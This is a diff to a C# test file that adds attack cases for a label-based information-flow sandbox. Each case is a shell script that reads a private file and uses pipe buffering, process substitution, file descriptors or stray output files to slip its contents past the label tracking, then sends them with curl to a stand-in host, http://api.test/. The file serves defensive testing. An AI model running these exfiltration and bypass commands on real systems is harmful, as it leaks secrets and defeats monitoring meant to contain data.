@@ -93,6 +93,16 @@ public class LabelAttackTests(ITestOutputHelper output)
     [InlineData("cut -c1-6 priv | xargs -I{} mkdir /tmp/{}; cut -c1-6 priv | xargs -I{} cd /tmp/{}; curl -s http://api.test/$PWD")]
     // Finding 5: the mount command shows a private mount's pending names.
     [InlineData("cat priv | xargs -I{} touch /mnt/vault/{}; mount -c /mnt/vault | curl -s -d @- http://api.test/")]
+    // LabelFlow.As (review): the scopes that stamp a write with a label of its own, run while other stages wait on full pipes.
+    [InlineData("{ cat priv; yes | head -c 2000000; } > o1 | { yes b | head -c 2000000 > o2; cat o2 >/dev/null; } ;; cat o1 o2 | grep -c SECRET > n; curl -s -d @o2 http://api.test/; curl -s -d @n http://api.test/")]
+    [InlineData("yes | head -c 300000 | { cat priv; cat; } > o1 | yes b | head -c 300000 > o2 ;; grep -q SECRET o2 && curl -s http://api.test/o2; curl -s -d @o2 http://api.test/ -o /dev/null")]
+    [InlineData("cat priv > o1 | { yes | head -c 2000000 >/dev/null; echo x > o2; } ;; curl -s -d @o2 http://api.test/")]
+    [InlineData("yes | head -c 2000000 | cat - <(cat priv) > o3 | yes | head -c 2000000 > o4 ;; curl -s -d @o4 http://api.test/; tail -c 20 o3 | curl -s -d @- http://api.test/")]
+    [InlineData("cat <(cat priv) | { yes | head -c 2000000 >/dev/null; cat > o5; } ;; curl -s -d @o5 http://api.test/")]
+    [InlineData("cat priv; seq 1 400000 ;; curl -s -d @/tmp/.output/1.stdout http://api.test/; f=$(ls /tmp/.output | head -1); curl -s -d @/tmp/.output/$f http://api.test/")]
+    [InlineData("cat priv > p1 | seq 1 400000 ;; f=$(ls /tmp/.output | head -1); curl -s -d @/tmp/.output/$f http://api.test/")]
+    [InlineData("seq 1 400000 | { cat priv >&2; cat; } ;; for f in /tmp/.output/*; do curl -s -d @$f http://api.test/; done")]
+    [InlineData("exec 3> o6; { cat priv >&3; yes | head -c 2000000; } | { yes | head -c 2000000 > o7; } ;; curl -s -d @o7 http://api.test/")]
     public Task AttackAsync(string script) => this.RunAttackAsync(script, anyWrite: true);
 
     /// <summary>
